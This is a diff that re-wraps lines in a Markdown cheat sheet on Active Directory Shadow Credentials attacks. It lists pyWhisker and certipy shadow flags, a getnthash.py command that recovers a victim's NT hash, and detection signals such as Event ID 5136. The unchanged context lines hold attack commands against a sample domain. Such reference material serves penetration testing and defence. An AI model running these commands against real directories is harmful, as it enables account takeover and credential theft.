@@ -2,7 +2,8 @@
 
 ## pyWhisker (<https://github.com/ShutdownRepo/pywhisker>)
 
-Invocation: `python3 pywhisker.py [auth] --target <obj> --action <action> [opts]`
+Invocation: `python3 pywhisker.py [auth] --target <obj> --action <action>
+[opts]`
 
 | Flag | Meaning |
 | ------ | --------- |
@@ -41,7 +42,8 @@ python3 pywhisker.py -d corp.local -u attacker -p 'Passw0rd!' \
 | `certipy shadow info` | Show Key Credential info |
 
 Key flags: `-u USER@DOMAIN`, `-p PW` / `-hashes :NT` / `-k -no-pass`,
-`-dc-ip IP`, `-account TARGET` (use trailing `$` for computers), `-ns IP`, `-dns-tcp`.
+`-dc-ip IP`, `-account TARGET` (use trailing `$` for computers), `-ns IP`,
+`-dns-tcp`.
 
 ### Example
 
@@ -68,5 +70,6 @@ python3 getnthash.py -key <AS-REP-KEY> corp.local/victim
 
 ## Detection signal
 
-- Event ID 5136 — modification of `msDS-KeyCredentialLink` (Directory Service Changes auditing).
+- Event ID 5136 — modification of `msDS-KeyCredentialLink` (Directory Service
+  Changes auditing).
 - BloodHound edge: `AddKeyCredentialLink`.
